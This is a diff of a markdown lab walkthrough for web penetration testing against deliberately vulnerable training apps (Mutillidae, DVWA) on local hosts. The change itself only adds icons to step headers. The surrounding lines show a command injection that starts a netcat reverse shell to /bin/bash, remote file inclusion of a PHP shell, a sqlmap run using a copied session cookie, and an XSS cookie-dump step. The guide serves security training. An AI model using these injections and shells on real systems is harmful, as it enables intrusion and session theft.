@@ -519,18 +519,18 @@ sqlmap       :left_right_arrow:
         - Run `$ sudo tcpdump -ni any icmp[icmptype]=icmp-echo`.
         - This tells *tcpdump* to not resolve names `-n`, listen on all intrfaces `-i any`,
         - and capture/display only icmp eho requests `icmp[icmptype]=icmp-echo`.
-    - *Firefox* > *Multillidae* page >
+    - :wrench: *Firefox* > *Multillidae* page >
         - Set *Hostname/IP:* > type `sec542.org; nc ping -c3 127.0.0.1`.
         - Click *Lookup DNS*.
     - **Shovel a Shell**
-    - *Terminal* >
+    - :wrench: *Terminal* >
         - Press *ctrl+c* to stop the tcpdump.
         - Run `$ nc -lvvnp 1337`.
         - This tells *netcat* to listen `-l` on port `-p` 1337 with verbose `-vv` output, and to not resolve names `-n`.
-    - *Firefox* > *Multillidae* page >
+    - :wrench: *Firefox* > *Multillidae* page >
         - Set *Hostname/IP:* > type `sec542.org; nc 127.0.0.1 1337 -e /bin/bash`.
         - Click *Lookup DNS*.
-    - *Terminal* >
+    - :wrench: *Terminal* >
             - There will be no welcome banner to indicate the shell.
             - Try a command: `uname -a`.
             - Press *ctrl+c* to stop the shell.
@@ -558,10 +558,10 @@ sqlmap       :left_right_arrow:
               ?>
               ```
             - Save the file.
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - Edit the URI in the address bar.
             - Visit `http://mutillidae/index.php?page=http://127.0.0.1/id.txt`.
-        - *Terminal* >
+        - :wrench: *Terminal* >
             - Run `$ gedit /var/www/html/shell.txt`
             - :pencil: Add the following lines:
               ```
@@ -570,10 +570,10 @@ sqlmap       :left_right_arrow:
               ?>
               ```
             - Save the file.
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - Edit the URI in the address bar.
             - Visit `http://mutillidae/index.php?page=http://127.0.0.1/shell.txt`.
-        - *Terminal* >
+        - :wrench: *Terminal* >
             - Open the backdoor listener: `nc 127.0.0.1 4242`.
             - There will be no welcome banner to indicate the shell.
             - Try a command: `uname -a`
@@ -627,7 +627,7 @@ sqlmap       :left_right_arrow:
     - **Authenticated Session Cookies**
         - [Enable ZAP][§a]
         - Login to a site, find the session cookie in ZAP, run *sqlmap* using the cookie.
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - Visit `http://dvwa`.
             - :key: Login *admin*, *password*.
             - Page sidebar > click *SQL Injection* button.
@@ -635,11 +635,11 @@ sqlmap       :left_right_arrow:
                 - Outputs without errors.
             - Submit *1'*.
                 - Outputs a MySQL error message.
-        - *ZAP* >
+        - :wrench: *ZAP* >
                 - *Sites* tab > select *Sites* > *http://dvwa/* > *vulnerabilities* > *GET:sqli(Submit,id)*.
                 - *Requests* tab > highlight *PHPSESSID...*.
                 - Right-click highlighted text > choose *Copy*.
-        - *Terminal* >
+        - :wrench: *Terminal* >
             - Run *sqlmap* replacing *PHPSESSID...* in the below command.
             - Run `$ sqlmap -u "http://dvwa/vulnerabilities/sqli/?id=1&Submit=submit --cookie="PHPSESSID..." --proxy http://localhost:8081 --batch`.
                 - Output shows the *id* parameter is vulnerable to 4 type of injections.
@@ -708,7 +708,7 @@ sqlmap       :left_right_arrow:
           <body onload="formChange();">
           ```
         - Save the file.
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - Open/Refresh */home/student/Desktop/JavaScript/index.html*.
         - Set *What is your favorite type of sushi?* > type 'Toro'.
         - Click *Submit Query*.
@@ -731,7 +731,7 @@ sqlmap       :left_right_arrow:
     - :wrench: *Terminal* >
         - Run `$ gedit ~/Desktop/xss_script.txt`.
         - Copy the file contents: press *Ctrl+A* to select all text, and then *Ctrl+C* to copy it.
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - Paste your clipboard into the address bar.
 
 
@@ -744,7 +744,7 @@ sqlmap       :left_right_arrow:
 
 
         - Visit the *?????????????*.
-    - *Terminal* >
+    - :wrench: *Terminal* >
         - Run `$ cat /tmp/cookiedump`.
 
 [:point_up:][↑]
